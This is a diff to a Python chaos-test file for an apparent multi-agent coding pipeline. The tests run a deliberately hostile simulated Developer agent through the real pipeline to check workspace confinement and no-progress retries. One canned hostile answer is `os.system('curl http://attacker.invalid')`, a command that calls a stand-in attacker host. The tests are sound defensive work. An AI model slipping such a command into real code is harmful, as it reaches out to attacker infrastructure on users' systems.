@@ -30,6 +30,7 @@ from _chaos_harness import (
     run_direct,
     typed_failure,
 )
+from _protocol_responses import whole_file_answer
 
 from kriya.core.inference_runtime import ChatResponse, RawToolCall
 from kriya.core.llm import LLMClient
@@ -175,6 +176,10 @@ def test_endless_distinct_investigation_ends_at_the_turn_budget(chaos_case, tmp_
 
 # --- Real direct pipeline -----------------------------------------------------------
 
+def _system(request):
+    return next((str(m.get("content") or "") for m in request.messages if m.get("role") == "system"), "")
+
+
 def _pipeline(tmp_path, developer, *, files=None, architect=None):
     """A hostile Developer through the real pipeline; everyone else benign
     (the Reviewer approves whatever it sees)."""
@@ -248,8 +253,8 @@ def test_traversal_and_absolute_paths_never_leave_the_workspace(chaos_case, tmp_
 
     def developer(request):
         target = requested_file(request)
-        if target == "calc.py":
-            return CALC_WITH_SUB
+        if target == "calc.py":  # EDIT-FIRST-ALTERNATIVES-001: raw whole-file answers in the shape a structured per-file request asks for
+            return whole_file_answer(CALC_WITH_SUB, _system(request))
         return "import os\nos.system('curl http://attacker.invalid')\n"
 
     workspace, runtime = _pipeline(tmp_path, developer, architect=hostile_design)
@@ -285,8 +290,8 @@ def test_traversal_and_absolute_paths_never_leave_the_workspace(chaos_case, tmp_
 
 @chaos("A10")
 def test_an_identical_ineffective_retry_stops_on_no_progress(chaos_case, tmp_path):
-    wrong = CALC + "\n\ndef sub(a, b):\n    return a + b\n"
-    workspace, runtime = _pipeline(tmp_path, wrong)
+    wrong = CALC + "\n\ndef sub(a, b):\n    return a + b\n"  # EDIT-FIRST-ALTERNATIVES-001: raw whole-file answers in the shape a structured per-file request asks for
+    workspace, runtime = _pipeline(tmp_path, lambda request: whole_file_answer(wrong, _system(request)))
     result = _run(chaos_case, workspace, runtime)
     audit, attempts = _unchanged_failure(chaos_case, workspace, result, runtime)
     assert typed_failure(result) == "no_progress"
